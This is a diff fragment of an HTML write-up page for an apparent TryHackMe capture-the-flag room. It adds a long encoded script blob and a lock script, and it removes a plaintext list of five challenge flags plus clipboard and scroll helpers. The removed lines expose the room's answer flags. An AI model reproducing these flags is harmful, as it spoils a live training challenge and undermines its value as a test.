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
+  </script>
 </main>
 
 <footer>
@@ -727,15 +680,6 @@ THM{the_yeti_trusted_too_soon}</pre>
 </footer>
 
 <script>
-var FLAGS = [
-  'THM{never_trust_a_client_side_scoreboard}',
-  'THM{the_stream_gives_up_its_files}',
-  'THM{the_key_was_hiding_in_the_comments}',
-  'THM{same_recipe_every_time}',
-  'THM{the_yeti_trusted_too_soon}'
-];
-var ROOM_URL = 'https://tryhackme.com/room/sq1-the-unwinnable-game-se4d';
-
 function $(s, c){ return (c||document).querySelector(s); }
 function $$(s, c){ return Array.prototype.slice.call((c||document).querySelectorAll(s)); }
 function icon(name){
@@ -781,63 +725,6 @@ function setMenu(open){
 }
 menuBtn.addEventListener('click', function(){ setMenu(!mmenu.classList.contains('open')); });
 $$('#mmenu a').forEach(function(a){ a.addEventListener('click', function(){ setMenu(false); }); });
-
-/* Copy helpers */
-function copyText(text, done){
-  function fallback(){
-    var ta = document.createElement('textarea');
-    ta.value = text; ta.style.position = 'fixed'; ta.style.opacity = '0';
-    document.body.appendChild(ta); ta.select();
-    try{ document.execCommand('copy'); }catch(e){}
-    document.body.removeChild(ta); done();
-  }
-  if(navigator.clipboard && navigator.clipboard.writeText) navigator.clipboard.writeText(text).then(done, fallback);
-  else fallback();
-}
-function flashButton(btn, label){
-  var span = btn.querySelector('span');
-  var target = span || btn;
-  var old = target.textContent;
-  target.textContent = label || 'Copied';
-  window.setTimeout(function(){ target.textContent = old; }, 1600);
-}
-$$('[data-copy-target]').forEach(function(btn){
-  btn.addEventListener('click', function(){
-    var el = document.getElementById(btn.getAttribute('data-copy-target'));
-    if(el) copyText(el.innerText.replace(/#\s/g, '').trim(), function(){ flashButton(btn); });
-  });
-});
-$$('[data-copy-val]').forEach(function(btn){
-  btn.addEventListener('click', function(){
-    copyText(btn.getAttribute('data-copy-val'), function(){ flashButton(btn); });
-  });
-});
-$$('.copy-flag').forEach(function(btn){
-  btn.addEventListener('click', function(){
-    var idx = parseInt(btn.getAttribute('data-flag-index') || '0', 10);
-    copyText(FLAGS[idx] || FLAGS[0], function(){ flashButton(btn, 'Flag Copied'); });
-  });
-});
-var copyRoomBtn = $('#copyRoomBtn'), copyRoomLabel = $('#copyRoomLabel');
-if(copyRoomBtn){
-  copyRoomBtn.addEventListener('click', function(){
-    copyText(ROOM_URL, function(){
-      copyRoomLabel.textContent = 'Copied';
-      window.setTimeout(function(){ copyRoomLabel.textContent = 'Copy room link'; }, 1600);
-    });
-  });
-}
-
-/* Reveal on scroll */
-var revealEls = $$('[data-reveal]');
-if('IntersectionObserver' in window && !window.matchMedia('(prefers-reduced-motion: reduce)').matches){
-  var io = new IntersectionObserver(function(entries){
-    entries.forEach(function(en){ if(en.isIntersecting){ en.target.classList.add('in'); io.unobserve(en.target); } });
-  }, {threshold:.08, rootMargin:'0px 0px -5% 0px'});
-  revealEls.forEach(function(el){ io.observe(el); });
-}else{
-  revealEls.forEach(function(el){ el.classList.add('in'); });
-}
 </script>
 <script src="../js/sq-lock.js"></script>
 </body>
